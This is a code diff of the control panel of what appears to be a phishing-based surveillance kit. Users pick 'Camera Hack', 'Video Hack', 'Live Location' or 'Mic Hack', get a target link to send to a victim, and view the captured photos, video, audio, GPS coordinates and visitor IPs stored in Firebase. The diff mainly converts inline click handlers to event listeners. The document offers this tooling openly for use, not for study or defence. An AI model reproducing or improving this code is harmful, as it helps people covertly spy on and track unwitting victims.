@@ -35,7 +35,7 @@
         <a class="btn-whatsapp" href="https://whatsapp.com/channel/0029VaUjhPYIt5rvVy9fpg3R" target="_blank" rel="noopener">Follow Channel 3</a>
       </div>
       <p style="margin:20px 0;color:#aaa;font-size:0.9rem;">After following all channels, click Verify</p>
-      <button class="btn" onclick="verifyChannels()">Verify & Unlock</button>
+      <button class="btn" id="verifyBtn">Verify & Unlock</button>
     </div>
 
     <!-- AUTH -->
@@ -43,8 +43,8 @@
       <h2>Create Account / Login</h2>
       <input type="email" id="email" placeholder="Email">
       <input type="password" id="password" placeholder="Password (min 6 characters)">
-      <button class="btn" onclick="register()">Create Account</button>
-      <button class="btn" onclick="login()">Login</button>
+      <button class="btn" id="registerBtn">Create Account</button>
+      <button class="btn" id="loginBtn">Login</button>
       <p id="authMsg" style="margin-top:10px;color:#ff003c;"></p>
     </div>
 
@@ -58,19 +58,19 @@
       <div class="card">
         <h2>Select Feature</h2>
         <div class="grid">
-          <div class="feature-card" onclick="generateLink('camera')">
+          <div class="feature-card" data-type="camera">
             <h3>📷 Camera Hack</h3>
             <p>Front + Back Camera</p>
           </div>
-          <div class="feature-card" onclick="generateLink('video')">
+          <div class="feature-card" data-type="video">
             <h3>🎥 Video Hack</h3>
             <p>Record video from camera</p>
           </div>
-          <div class="feature-card" onclick="generateLink('location')">
+          <div class="feature-card" data-type="location">
             <h3>📍 Live Location</h3>
             <p>GPS + coordinates</p>
           </div>
-          <div class="feature-card" onclick="generateLink('mic')">
+          <div class="feature-card" data-type="mic">
             <h3>🎙️ Mic Hack</h3>
             <p>Voice recorder</p>
           </div>
@@ -78,7 +78,7 @@
         <div id="linkBox" class="hidden" style="margin-top:20px;">
           <p>Target Link (send this to target):</p>
           <input type="text" id="generatedLink" readonly>
-          <button class="btn" onclick="copyLink()">Copy Link</button>
+          <button class="btn" id="copyBtn">Copy Link</button>
         </div>
       </div>
 
@@ -92,7 +92,7 @@
         <div id="visitorsIp" class="ip-list"></div>
       </div>
 
-      <button class="btn btn-danger" onclick="logout()">Logout</button>
+      <button class="btn btn-danger" id="logoutBtn">Logout</button>
     </div>
   </div>
   <a href="admin.html" class="admin-link">.</a>
@@ -102,18 +102,23 @@
 
     let currentUser = null;
 
-    // Lock check
+    // ===== LOCK / UNLOCK =====
+    function unlockTool() {
+      localStorage.setItem('nz_unlocked', 'true');
+      document.getElementById('lockSection').classList.add('hidden');
+      document.getElementById('authSection').classList.remove('hidden');
+    }
+
+    // check on load
     if (localStorage.getItem('nz_unlocked') === 'true') {
       document.getElementById('lockSection').classList.add('hidden');
       document.getElementById('authSection').classList.remove('hidden');
     }
 
-    window.verifyChannels = () => {
-      localStorage.setItem('nz_unlocked', 'true');
-      document.getElementById('lockSection').classList.add('hidden');
-      document.getElementById('authSection').classList.remove('hidden');
-    };
+    // Verify button
+    document.getElementById('verifyBtn').addEventListener('click', unlockTool);
 
+    // ===== AUTH =====
     onAuthStateChanged(auth, user => {
       if (user) {
         currentUser = user;
@@ -130,7 +135,7 @@
       }
     });
 
-    window.register = async () => {
+    document.getElementById('registerBtn').addEventListener('click', async () => {
       const email = document.getElementById('email').value.trim();
       const pass = document.getElementById('password').value;
       if (!email || pass.length < 6) {
@@ -143,9 +148,9 @@
       } catch (e) {
         document.getElementById('authMsg').textContent = e.message;
       }
-    };
+    });
 
-    window.login = async () => {
+    document.getElementById('loginBtn').addEventListener('click', async () => {
       const email = document.getElementById('email').value.trim();
       const pass = document.getElementById('password').value;
       try {
@@ -153,33 +158,38 @@
       } catch (e) {
         document.getElementById('authMsg').textContent = e.message;
       }
-    };
+    });
 
-    window.logout = () => signOut(auth);
+    document.getElementById('logoutBtn').addEventListener('click', () => signOut(auth));
 
-    window.generateLink = (type) => {
-      if (!currentUser) return;
-      const linkId = push(ref(db, 'links')).key;
-      const data = {
-        type: type,
-        creatorUid: currentUser.uid,
-        creatorEmail: currentUser.email,
-        createdAt: Date.now(),
-        hits: 0
-      };
-      set(ref(db, 'links/' + linkId), data);
-      const url = location.origin + '/target.html?id=' + linkId + '&type=' + type;
-      document.getElementById('generatedLink').value = url;
-      document.getElementById('linkBox').classList.remove('hidden');
-    };
+    // ===== GENERATE LINK =====
+    document.querySelectorAll('.feature-card').forEach(card => {
+      card.addEventListener('click', () => {
+        if (!currentUser) return;
+        const type = card.getAttribute('data-type');
+        const linkId = push(ref(db, 'links')).key;
+        const data = {
+          type: type,
+          creatorUid: currentUser.uid,
+          creatorEmail: currentUser.email,
+          createdAt: Date.now(),
+          hits: 0
+        };
+        set(ref(db, 'links/' + linkId), data);
+        const url = location.origin + '/target.html?id=' + linkId + '&type=' + type;
+        document.getElementById('generatedLink').value = url;
+        document.getElementById('linkBox').classList.remove('hidden');
+      });
+    });
 
-    window.copyLink = () => {
+    document.getElementById('copyBtn').addEventListener('click', () => {
       const input = document.getElementById('generatedLink');
       input.select();
       navigator.clipboard.writeText(input.value);
       alert('Link copied to clipboard');
-    };
+    });
 
+    // ===== LOAD DATA =====
     function loadUserData() {
       onValue(ref(db, 'captures'), snap => {
         const box = document.getElementById('userCaptures');
@@ -195,7 +205,11 @@
             if (d.video) div.innerHTML += '<video src="' + d.video + '" controls style="max-width:200px;display:block;margin:5px 0;"></video>';
             if (d.audio) div.innerHTML += '<audio src="' + d.audio + '" controls style="display:block;margin:5px 0;"></audio>';
             if (d.lat) div.innerHTML += '<p>Lat: ' + d.lat + ' | Lng: ' + d.lng + '</p>';
-            div.innerHTML += '<button class="btn btn-danger" onclick="deleteCapture(\'' + child.key + '\')">Delete</button>';
+            const delBtn = document.createElement('button');
+            delBtn.className = 'btn btn-danger';
+            delBtn.textContent = 'Delete';
+            delBtn.onclick = () => remove(ref(db, 'captures/' + child.key));
+            div.appendChild(delBtn);
             box.appendChild(div);
           }
         });
@@ -210,10 +224,6 @@
         });
       });
     }
-
-    window.deleteCapture = (key) => {
-      remove(ref(db, 'captures/' + key));
-    };
 
     async function logVisitor() {
       try {
